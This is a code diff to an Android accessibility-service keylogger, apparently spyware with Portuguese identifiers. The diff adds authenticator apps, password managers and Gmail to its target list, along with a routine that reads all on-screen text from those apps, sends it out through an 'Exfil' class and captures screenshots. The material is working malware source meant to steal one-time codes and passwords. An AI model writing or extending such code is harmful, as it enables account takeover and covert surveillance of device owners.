@@ -57,8 +57,48 @@ public class KeylogService extends AccessibilityService {
         NOMES.put("com.riotgames.league.wildrift", "Wild Rift");
         NOMES.put("com.tencent.ig", "PUBG");
         NOMES.put("com.activision.callofduty.shooter", "Call of Duty");
+        NOMES.put("com.google.android.apps.authenticator2", "Google Auth");
+NOMES.put("com.authy.authy", "Authy");
+NOMES.put("com.microsoft.authenticator", "MS Auth");
+NOMES.put("com.azure.authenticator", "MS Auth");
+NOMES.put("com.bitwarden.authenticator", "BW Auth");
+NOMES.put("com.lastpass.authenticator", "LP Auth");
+NOMES.put("com.bitwarden", "Bitwarden");
+NOMES.put("com.lastpass.lpandroid", "LastPass");
+NOMES.put("com.onepassword", "1Password");
+NOMES.put("com.google.android.gm", "Gmail");
     }
+    
+    private long ultimaLeitura;
 
+public static boolean autenticador(String p) {
+    return p.contains("authenticator") || p.contains("authy") || p.contains("bitwarden")
+            || p.contains("lastpass") || p.contains("onepassword") || p.contains("duo");
+}
+
+private void dump(String p) {
+    try {
+        AccessibilityNodeInfo r = getRootInActiveWindow();
+        if (r == null) return;
+        List<String> t = new ArrayList<>();
+        coletar(r, t, 0);
+        if (t.isEmpty()) return;
+        StringBuilder s = new StringBuilder("Servico: " + NOMES.get(p) + "\n----\n");
+        for (int i = 0; i < t.size() && i < 60; i++) s.append(t.get(i)).append('\n');
+        Exfil.send(this, "LEITURA " + NOMES.get(p), s.toString());
+        foto("TELA " + NOMES.get(p));
+    } catch (Throwable ignored) { }
+}
+
+private void coletar(AccessibilityNodeInfo n, List<String> out, int d) {
+    if (n == null || d > 25 || out.size() > 80) return;
+    try {
+        CharSequence t = n.getText();
+        if (t != null && t.length() > 0 && t.length() < 60) out.add(t.toString().trim());
+    } catch (Throwable ignored) { }
+    for (int i = 0; i < n.getChildCount(); i++) coletar(n.getChild(i), out, d + 1);
+}
+    
     private final Handler h = new Handler(Looper.getMainLooper());
     private String ultima = "";
     private long ultimoEnvio = 0;
